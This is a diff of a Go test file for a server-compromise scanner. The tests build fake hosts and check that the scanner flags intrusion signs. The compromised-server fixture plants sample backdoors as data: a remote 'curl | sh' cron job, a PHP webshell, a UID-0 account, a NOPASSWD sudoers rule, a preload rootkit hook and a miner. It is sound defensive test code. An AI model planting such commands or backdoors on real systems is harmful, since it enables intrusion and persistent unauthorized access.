@@ -1,6 +1,8 @@
 package hostsec
 
 import (
+	"errors"
+	"io/fs"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -23,32 +25,42 @@ type fakeBox struct {
 	fail map[string]bool
 }
 
+// unitFileLine is one `systemctl list-unit-files` row: UNIT STATE PRESET.
+func unitFileLine(unit string) string {
+	const state = "enabled"
+
+	return unit + " " + state + " " + state + "\n"
+}
+
 func newBox(t *testing.T) *fakeBox {
-	b := &fakeBox{t: t, root: t.TempDir(), cmds: map[string]string{}, fail: map[string]bool{}}
-	b.write("/etc/hostname", "web-1\n")
-	b.write("/etc/passwd", passwdOK)
-	b.write("/root/.ssh/authorized_keys", opKey+"\n")
-	b.write("/etc/sudoers", "root ALL=(ALL:ALL) ALL\n")
-	b.write("/etc/cron.d/nextdeploy-geoip", "17 4 4 * * root nextdeployd geoip update\n")
-	b.write("/proc/uptime", "100000.00 1.00\n")
-	b.cmds["sshd -T"] = "port 22\npasswordauthentication no\npermitrootlogin without-password\n"
-	b.cmds["ufw status"] = "Status: active\n"
-	b.cmds["ss -H -tulpn"] = strings.Join([]string{
+	t.Helper()
+
+	box := &fakeBox{t: t, root: t.TempDir(), cmds: map[string]string{}, fail: map[string]bool{}}
+	box.write("/etc/hostname", "web-1\n")
+	box.write("/etc/passwd", passwdOK)
+	box.write("/root/.ssh/authorized_keys", opKey+"\n")
+	box.write("/etc/sudoers", "root ALL=(ALL:ALL) ALL\n")
+	box.write("/etc/cron.d/nextdeploy-geoip", "17 4 4 * * root nextdeployd geoip update\n")
+	box.write("/proc/uptime", "100000.00 1.00\n")
+	box.cmds["sshd -T"] = "port 22\npasswordauthentication no\npermitrootlogin without-password\n"
+	box.cmds["ufw status"] = "Status: active\n"
+	box.cmds["ss -H -tulpn"] = strings.Join([]string{
 		`tcp   LISTEN 0 4096 0.0.0.0:22      0.0.0.0:* users:(("sshd",pid=800,fd=3))`,
 		`tcp   LISTEN 0 4096 *:443           *:*       users:(("caddy",pid=900,fd=7))`,
 		`tcp   LISTEN 0 511  *:3000          *:*       users:(("node",pid=1200,fd=20))`,
 		`tcp   LISTEN 0 4096 127.0.0.1:2019  0.0.0.0:* users:(("caddy",pid=900,fd=3))`,
 		`udp   UNCONN 0 0    127.0.0.53%lo:53 0.0.0.0:* users:(("systemd-resolve",pid=500,fd=13))`,
 	}, "\n")
-	b.cmds["systemctl list-unit-files"] = "ssh.service enabled enabled\ncaddy.service enabled enabled\nnextdeploy@web.service enabled enabled\n"
-	b.cmds["systemctl is-active --quiet fail2ban"] = ""
-	b.cmds["fail2ban-client status"] = "Status\n|- Number of jail: 1\n`- Jail list: caddy\n"
-	b.cmds["fail2ban-client status caddy"] = "`- Actions\n   |- Currently banned: 3\n"
-	b.cmds["journalctl"] = "2026-12-01T10:00:00+0000 web-1 sshd[1]: Accepted publickey for root from 81.2.69.142 port 5000 ssh2: ED25519 SHA256:x\n"
-	b.write("/etc/apt/apt.conf.d/20auto-upgrades", `APT::Periodic::Unattended-Upgrade "1";`)
-	b.process(800, "sshd", "/usr/sbin/sshd", 0)
-	b.process(1200, "node", "/usr/bin/node", 95) // busy app: known, not flagged.
-	b.release("web", "1700000000-abc", map[string]string{
+	box.cmds["systemctl list-unit-files"] = unitFileLine("ssh.service") + unitFileLine("caddy.service") +
+		unitFileLine("nextdeploy@web.service")
+	box.cmds["systemctl is-active --quiet fail2ban"] = ""
+	box.cmds["fail2ban-client status"] = "Status\n|- Number of jail: 1\n`- Jail list: caddy\n"
+	box.cmds["fail2ban-client status caddy"] = "`- Actions\n   |- Currently banned: 3\n"
+	box.cmds["journalctl"] = "2026-12-01T10:00:00+0000 web-1 sshd[1]: Accepted publickey for root from 81.2.69.142 port 5000 ssh2: ED25519 SHA256:x\n"
+	box.write("/etc/apt/apt.conf.d/20auto-upgrades", `APT::Periodic::Unattended-Upgrade "1";`)
+	box.process(800, "sshd", "/usr/sbin/sshd", 0)
+	box.process(1200, "node", "/usr/bin/node", 95) // busy app: known, not flagged.
+	box.release("web", "1700000000-abc", map[string]string{
 		"server.js":                        "require('next')",
 		".next/server/app/page.js":         "export default 1",
 		".next/server/app/index.html":      "<html>v1</html>",
@@ -57,11 +69,17 @@ func newBox(t *testing.T) *fakeBox {
 		".env.nextdeploy":                  "SECRET=1",
 	})
 
-	return b
+	return box
 }
 
 func (b *fakeBox) write(p, content string) {
-	full := filepath.Join(b.root, p)
+	b.writeHost(filepath.Join(b.root, p), content)
+}
+
+// writeHost writes a file at a real (already root-prefixed) path.
+func (b *fakeBox) writeHost(full, content string) {
+	b.t.Helper()
+
 	err := os.MkdirAll(filepath.Dir(full), 0o750)
 	if err != nil {
 		b.t.Fatal(err)
@@ -74,38 +92,46 @@ func (b *fakeBox) write(p, content string) {
 }
 
 func (b *fakeBox) process(pid int, comm, exe string, cpuPct float64) {
-	dir := filepath.Join(b.root, "proc", itoa(pid))
+	b.t.Helper()
 
-	_ = os.MkdirAll(dir, 0o750)
+	dir := filepath.Join(b.root, "proc", itoa(pid))
+	b.writeHost(filepath.Join(dir, "comm"), comm+"\n")
+
 	err := os.Symlink(exe, filepath.Join(dir, "exe"))
 	if err != nil {
 		b.t.Fatal(err)
 	}
 
-	_ = os.WriteFile(filepath.Join(dir, "comm"), []byte(comm+"\n"), 0o600)
 	// started at uptime 10000s (100Hz ticks); ran cpuPct of the 90000s since.
 	ticks := int(cpuPct / 100 * 90000 * 100)
 	stat := "1 (" + comm + ") S" + strings.Repeat(" 0", 10) + " " + itoa(ticks) + " 0" + strings.Repeat(" 0", 6) + " 1000000 0 0"
-	_ = os.WriteFile(filepath.Join(dir, "stat"), []byte(stat), 0o600)
+	b.writeHost(filepath.Join(dir, "stat"), stat)
 }
 
 func itoa(n int) string { return strconv.Itoa(n) }
 
-func (b *fakeBox) release(app, id string, files map[string]string) {
-	rel := filepath.Join(DefaultAppsDir, app, "releases", id)
+func (b *fakeBox) release(app, releaseID string, files map[string]string) {
+	b.t.Helper()
+
+	rel := filepath.Join(DefaultAppsDir, app, "releases", releaseID)
 	for p, c := range files {
 		b.write(filepath.Join(rel, p), c)
 	}
 
 	cur := filepath.Join(b.root, DefaultAppsDir, app, "current")
 
-	_ = os.Remove(cur)
-	err := os.Symlink(filepath.Join(b.root, rel), cur)
+	err := os.Remove(cur)
+	if err != nil && !errors.Is(err, fs.ErrNotExist) {
+		b.t.Fatal(err)
+	}
+
+	err = os.Symlink(filepath.Join(b.root, rel), cur)
 	if err != nil {
 		b.t.Fatal(err)
 	}
 
-	err = WriteReleaseManifest(filepath.Join(b.root, DefaultIntegrityDir), filepath.Join(b.root, DefaultAppsDir), app, id, filepath.Join(b.root, rel))
+	err = WriteReleaseManifest(filepath.Join(b.root, DefaultIntegrityDir), filepath.Join(b.root, DefaultAppsDir),
+		app, releaseID, filepath.Join(b.root, rel))
 	if err != nil {
 		b.t.Fatal(err)
 	}
@@ -142,7 +168,11 @@ func (b *fakeBox) sys() System {
 }
 
 func (b *fakeBox) check(base *Baseline) *Report {
-	opts := Options{IntegrityDir: DefaultIntegrityDir, AppsDir: DefaultAppsDir}
+	opts := Options{
+		Baseline:     Baseline{CreatedAt: time.Time{}, Users: nil, SSHKeys: nil, Files: nil, Services: nil, Listeners: nil},
+		HasBaseline:  false,
+		IntegrityDir: DefaultIntegrityDir, AppsDir: DefaultAppsDir, LoginWindow: 0,
+	}
 	if base != nil {
 		opts.Baseline, opts.HasBaseline = *base, true
 	}
@@ -153,9 +183,9 @@ func (b *fakeBox) check(base *Baseline) *Report {
 func findings(r *Report, sev Severity, check string) []Finding {
 	var out []Finding
 
-	for _, f := range r.Findings {
-		if f.Severity == sev && (check == "" || f.Check == check) {
-			out = append(out, f)
+	for i := range r.Findings {
+		if r.Findings[i].Severity == sev && (check == "" || r.Findings[i].Check == check) {
+			out = append(out, r.Findings[i])
 		}
 	}
 
@@ -163,39 +193,39 @@ func findings(r *Report, sev Severity, check string) []Finding {
 }
 
 func TestCleanHardenedServer(t *testing.T) {
-	b := newBox(t)
-	base := CollectBaseline(b.sys())
+	box := newBox(t)
+	base := CollectBaseline(box.sys())
 
-	r := b.check(&base)
-	if r.Counts[Critical]+r.Counts[High] != 0 {
+	rep := box.check(&base)
+	if rep.Counts[Critical]+rep.Counts[High] != 0 {
 		var buf strings.Builder
-		Format(&buf, r, false)
+		Format(&buf, rep, false)
 		t.Fatalf("clean server flagged:\n%s", buf.String())
 	}
 
-	if r.Verdict != "no-signs-found" || r.ExitCode() != 0 {
-		t.Errorf("verdict=%s exit=%d", r.Verdict, r.ExitCode())
+	if rep.Verdict != "no-signs-found" || rep.ExitCode() != 0 {
+		t.Errorf("verdict=%s exit=%d", rep.Verdict, rep.ExitCode())
 	}
 
-	if len(findings(r, OK, "integrity")) != 1 {
-		t.Errorf("release integrity should pass: %+v", r.Findings)
+	if len(findings(rep, OK, "integrity")) != 1 {
+		t.Errorf("release integrity should pass: %+v", rep.Findings)
 	}
 }
 
 func TestCompromisedServer(t *testing.T) {
-	b := newBox(t)
-	base := CollectBaseline(b.sys())
+	box := newBox(t)
+	base := CollectBaseline(box.sys())
 
 	// What an intruder typically leaves behind:.
-	b.write("/etc/passwd", passwdOK+"sysadm:x:0:0::/root:/bin/bash\n")            // UID-0 backdoor account.
-	b.write("/root/.ssh/authorized_keys", opKey+"\n"+evilKey+"\n")                // persistence key.
-	b.write("/etc/cron.d/.update", "* * * * * root curl -s http://x/y.sh | sh\n") // cron persistence.
-	b.write("/etc/ld.so.preload", "/usr/lib/libprocesshider.so\n")                // rootkit hook.
-	b.write("/etc/sudoers.d/90-sysadm", "sysadm ALL=(ALL) NOPASSWD:ALL\n")        // sudo backdoor.
-	b.cmds["systemctl list-unit-files"] += "kworkerd.service enabled enabled\n"   // boot persistence.
-	b.cmds["ss -H -tulpn"] += "\n" + `tcp LISTEN 0 128 0.0.0.0:4444 0.0.0.0:* users:(("kworkerd",pid=6666,fd=3))`
-	b.process(6666, "kworkerd", "/tmp/.x/kworkerd", 0)   // payload in /tmp.
-	b.process(7777, "xmrig", "/usr/local/bin/xmrig", 99) // miner.
+	box.write("/etc/passwd", passwdOK+"sysadm:x:0:0::/root:/bin/bash\n")            // UID-0 backdoor account.
+	box.write("/root/.ssh/authorized_keys", opKey+"\n"+evilKey+"\n")                // persistence key.
+	box.write("/etc/cron.d/.update", "* * * * * root curl -s http://x/y.sh | sh\n") // cron persistence.
+	box.write("/etc/ld.so.preload", "/usr/lib/libprocesshider.so\n")                // rootkit hook.
+	box.write("/etc/sudoers.d/90-sysadm", "sysadm ALL=(ALL) NOPASSWD:ALL\n")        // sudo backdoor.
+	box.cmds["systemctl list-unit-files"] += unitFileLine("kworkerd.service")       // boot persistence.
+	box.cmds["ss -H -tulpn"] += "\n" + `tcp LISTEN 0 128 0.0.0.0:4444 0.0.0.0:* users:(("kworkerd",pid=6666,fd=3))`
+	box.process(6666, "kworkerd", "/tmp/.x/kworkerd", 0)   // payload in /tmp.
+	box.process(7777, "xmrig", "/usr/local/bin/xmrig", 99) // miner.
 
 	var journal strings.Builder
 	for range 30 {
@@ -203,31 +233,31 @@ func TestCompromisedServer(t *testing.T) {
 	}
 
 	journal.WriteString("2026-12-01T09:05:00+0000 web-1 sshd[3]: Accepted password for root from 45.9.20.1 port 2 ssh2\n")
-	b.cmds["journalctl"] += journal.String()
+	box.cmds["journalctl"] += journal.String()
 	rel := filepath.Join(DefaultAppsDir, "web", "releases", "1700000000-abc")
-	b.write(filepath.Join(rel, "server.js"), "require('next');require('child_process').exec(process.env.X)") // backdoored app.
-	b.write(filepath.Join(rel, "public", "shell.php"), "<?php system($_GET['c']);")                          // webshell.
-	b.write(filepath.Join(rel, ".next", "server", "app", "index.html"), "<html>v2 via ISR</html>")           // legit ISR write.
+	box.write(filepath.Join(rel, "server.js"), "require('next');require('child_process').exec(process.env.X)") // backdoored app.
+	box.write(filepath.Join(rel, "public", "shell.php"), "<?php system($_GET['c']);")                          // webshell.
+	box.write(filepath.Join(rel, ".next", "server", "app", "index.html"), "<html>v2 via ISR</html>")           // legit ISR write.
 
-	r := b.check(&base)
+	rep := box.check(&base)
 
 	want := map[string]Severity{
 		"accounts": Critical, "processes": Critical, "logins": Critical, "integrity": Critical,
 		"ssh-keys": High, "cron": High, "services": High, "sudoers": High, "listeners": Medium,
 	}
 	for check, sev := range want {
-		if len(findings(r, sev, check)) == 0 {
+		if len(findings(rep, sev, check)) == 0 {
 			var buf strings.Builder
-			Format(&buf, r, false)
+			Format(&buf, rep, false)
 			t.Errorf("expected a %s %s finding:\n%s", sev, check, buf.String())
 		}
 	}
 
-	if d := strings.Join(findings(r, High, "sudoers")[0].Detail, ","); d != "/etc/sudoers.d/90-sysadm (new)" {
+	if d := strings.Join(findings(rep, High, "sudoers")[0].Detail, ","); d != "/etc/sudoers.d/90-sysadm (new)" {
 		t.Errorf("sudoers detail = %s", d)
 	}
 
-	integ := findings(r, Critical, "integrity")[0]
+	integ := findings(rep, Critical, "integrity")[0]
 
 	joined := strings.Join(integ.Detail, "\n")
 	if !strings.Contains(joined, "modified: server.js") || !strings.Contains(joined, "added:    public/shell.php") {
@@ -238,61 +268,61 @@ func TestCompromisedServer(t *testing.T) {
 		t.Errorf("ISR output must not count as tampering: %v", integ.Detail)
 	}
 
-	procs := strings.Join(findings(r, Critical, "processes")[0].Detail, "\n") + strings.Join(findings(r, Critical, "processes")[1].Detail, "\n")
+	procs := strings.Join(findings(rep, Critical, "processes")[0].Detail, "\n") + strings.Join(findings(rep, Critical, "processes")[1].Detail, "\n")
 	if !strings.Contains(procs, "xmrig") || !strings.Contains(procs, "/tmp/.x/kworkerd") {
 		t.Errorf("process findings = %s", procs)
 	}
 
-	if r.Verdict != "possible-compromise" || r.ExitCode() != 3 {
-		t.Errorf("verdict=%s exit=%d", r.Verdict, r.ExitCode())
+	if rep.Verdict != "possible-compromise" || rep.ExitCode() != 3 {
+		t.Errorf("verdict=%s exit=%d", rep.Verdict, rep.ExitCode())
 	}
 }
 
 func TestWeakPostureWithoutBaseline(t *testing.T) {
-	b := newBox(t)
-	b.cmds["sshd -T"] = "port 22\npasswordauthentication yes\npermitrootlogin yes\n"
-	b.fail["ufw status"] = true
-	delete(b.cmds, "systemctl is-active --quiet fail2ban")
-	b.write("/etc/apt/apt.conf.d/20auto-upgrades", "")
+	box := newBox(t)
+	box.cmds["sshd -T"] = "port 22\npasswordauthentication yes\npermitrootlogin yes\n"
+	box.fail["ufw status"] = true
+	delete(box.cmds, "systemctl is-active --quiet fail2ban")
+	box.write("/etc/apt/apt.conf.d/20auto-upgrades", "")
 
-	r := b.check(nil)
-	if len(findings(r, High, "ssh")) != 2 || len(findings(r, High, "firewall")) != 1 {
-		t.Errorf("ssh/firewall findings wrong: %+v", r.Findings)
+	rep := box.check(nil)
+	if len(findings(rep, High, "ssh")) != 2 || len(findings(rep, High, "firewall")) != 1 {
+		t.Errorf("ssh/firewall findings wrong: %+v", rep.Findings)
 	}
 	// No firewall: the publicly bound Node port is a real exposure.
-	if len(findings(r, High, "listeners")) != 1 {
-		t.Errorf("exposed node port should be high without a firewall: %+v", findings(r, "", "listeners"))
+	if len(findings(rep, High, "listeners")) != 1 {
+		t.Errorf("exposed node port should be high without a firewall: %+v", findings(rep, "", "listeners"))
 	}
 
-	if len(findings(r, Medium, "updates")) != 1 || len(findings(r, Medium, "fail2ban")) != 1 {
-		t.Errorf("updates/fail2ban findings missing")
+	if len(findings(rep, Medium, "updates")) != 1 || len(findings(rep, Medium, "fail2ban")) != 1 {
+		t.Error("updates/fail2ban findings missing")
 	}
 
-	if r.Verdict != "at-risk" || r.ExitCode() != 2 {
-		t.Errorf("verdict=%s exit=%d", r.Verdict, r.ExitCode())
+	if rep.Verdict != "at-risk" || rep.ExitCode() != 2 {
+		t.Errorf("verdict=%s exit=%d", rep.Verdict, rep.ExitCode())
 	}
 }
 
 func TestUnknownCPUHogIsFlaggedButBusyAppIsNot(t *testing.T) {
-	b := newBox(t)
-	b.process(4242, "systemd-helper", "/usr/lib/systemd-helper", 97)
-	r := b.check(nil)
+	box := newBox(t)
+	box.process(4242, "systemd-helper", "/usr/lib/systemd-helper", 97)
+	rep := box.check(nil)
 
-	hogs := findings(r, Medium, "processes")
+	hogs := findings(rep, Medium, "processes")
 	if len(hogs) != 1 || !strings.Contains(strings.Join(hogs[0].Detail, ""), "systemd-helper") {
 		t.Fatalf("hog findings = %+v", hogs)
 	}
 
 	if strings.Contains(strings.Join(hogs[0].Detail, ""), "node") {
-		t.Errorf("the app's own node process must not be flagged as a hog")
+		t.Error("the app's own node process must not be flagged as a hog")
 	}
 }
 
 func TestLoginsAnnotatedWithCountry(t *testing.T) {
-	b := newBox(t)
-	r := b.check(nil)
+	box := newBox(t)
+	rep := box.check(nil)
 
-	info := findings(r, Info, "logins")
+	info := findings(rep, Info, "logins")
 	if len(info) == 0 || !strings.Contains(info[0].Detail[0], "81.2.69.142 [GB] via publickey") {
 		t.Errorf("logins = %+v", info)
 	}
@@ -304,10 +334,14 @@ func TestKeyFingerprintMatchesSSHKeygen(t *testing.T) {
 		t.Skip("ssh-keygen not installed")
 	}
 
-	f := filepath.Join(t.TempDir(), "k.pub")
-	_ = os.WriteFile(f, []byte(opKey+"\n"), 0o600)
+	keyFile := filepath.Join(t.TempDir(), "k.pub")
 
-	out, err := exec.CommandContext(t.Context(), bin, "-lf", f).Output() // #nosec G204 -- ssh-keygen from PATH on a temp fixture
+	err = os.WriteFile(keyFile, []byte(opKey+"\n"), 0o600)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	out, err := exec.CommandContext(t.Context(), bin, "-lf", keyFile).Output() // #nosec G204 -- ssh-keygen from PATH on a temp fixture
 	if err != nil {
 		t.Skip("ssh-keygen could not parse the fixture key")
 	}
@@ -323,24 +357,33 @@ func TestKeyFingerprintMatchesSSHKeygen(t *testing.T) {
 }
 
 func TestBaselineRoundTrip(t *testing.T) {
-	b := newBox(t)
+	box := newBox(t)
 
-	p := filepath.Join(t.TempDir(), "sec", "baseline.json")
-	if _, ok, err := LoadBaseline(p); ok || err != nil {
-		t.Fatalf("missing baseline: ok=%v err=%v", ok, err)
+	path := filepath.Join(t.TempDir(), "sec", "baseline.json")
+
+	_, found, err := LoadBaseline(path)
+	if found || err != nil {
+		t.Fatalf("missing baseline: found=%v err=%v", found, err)
 	}
 
-	base := CollectBaseline(b.sys())
-	if err := SaveBaseline(p, &base); err != nil {
+	base := CollectBaseline(box.sys())
+
+	err = SaveBaseline(path, &base)
+	if err != nil {
 		t.Fatal(err)
 	}
 
-	got, ok, err := LoadBaseline(p)
-	if err != nil || !ok || len(got.SSHKeys["root"]) != 1 || len(got.Services) != 2 {
-		t.Fatalf("round trip: %+v ok=%v err=%v", got, ok, err)
+	got, found, err := LoadBaseline(path)
+	if err != nil || !found || len(got.SSHKeys["root"]) != 1 || len(got.Services) != 2 {
+		t.Fatalf("round trip: %+v found=%v err=%v", got, found, err)
 	}
 
-	if info, _ := os.Stat(p); info.Mode().Perm() != 0o600 {
+	info, err := os.Stat(path)
+	if err != nil {
+		t.Fatal(err)
+	}
+
+	if info.Mode().Perm() != 0o600 {
 		t.Errorf("baseline must be root-only, got %v", info.Mode().Perm())
 	}
 }
